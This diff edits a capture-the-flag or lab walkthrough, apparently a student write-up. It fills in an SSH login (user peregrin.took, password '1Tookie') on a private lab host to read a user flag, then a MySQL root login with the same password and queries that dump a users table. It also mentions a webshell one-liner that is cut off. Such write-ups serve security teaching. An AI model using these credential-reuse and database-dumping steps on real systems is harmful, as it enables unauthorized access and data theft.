@@ -113,14 +113,14 @@ $db_name = 'appdb';
 
 ### Step 7 — SSH as an Authorized User, Capture User Flag
 ```bash
-ssh [username]@10.0.5.25
-
-# Once in:
-whoami
-id
-find / -name "user-flag*" 2>/dev/null
-cat ~/user-flag.txt
+ssh peregrin.took@10.0.5.25
+password: 1Tookie
+# Once logged in
+ls   # You should see user-flag.txt
+cat user-flag.txt
 ```
+<img width="633" height="156" alt="image" src="https://github.com/user-attachments/assets/92196b1d-e12c-469e-abf7-20b9cf4356a8" />
+<img width="430" height="81" alt="image" src="https://github.com/user-attachments/assets/fbb4d9f6-a4ba-4d28-ac37-7dc586732c32" />
 
 ---
 
@@ -130,16 +130,23 @@ cat ~/user-flag.txt
 
 The database is bound to localhost — not visible externally in nmap. Use creds from Deliverable 6:
 ```bash
-mysql -u [db_user] -p[db_password] -h localhost [db_name]
+mysql -u root -p 1Tookie
 ```
 ```sql
--- Enumerate
 SHOW DATABASES;
 USE [db_name];
 SHOW TABLES;
 DESCRIBE users;
 SELECT * FROM users;
 ```
+
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/2396bcb0-ce8f-467a-a70a-140a17f5a818" />
+
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/06c6947f-7c8b-4d56-a8fb-9c1f441c04c1" />
+
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/680d5136-85a5-4f78-ba57-7f61a0811505" />
+
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/43ec5733-4741-4fd1-9220-38069a6c2a54" />
 
 One-liner via webshell:
 ```bash
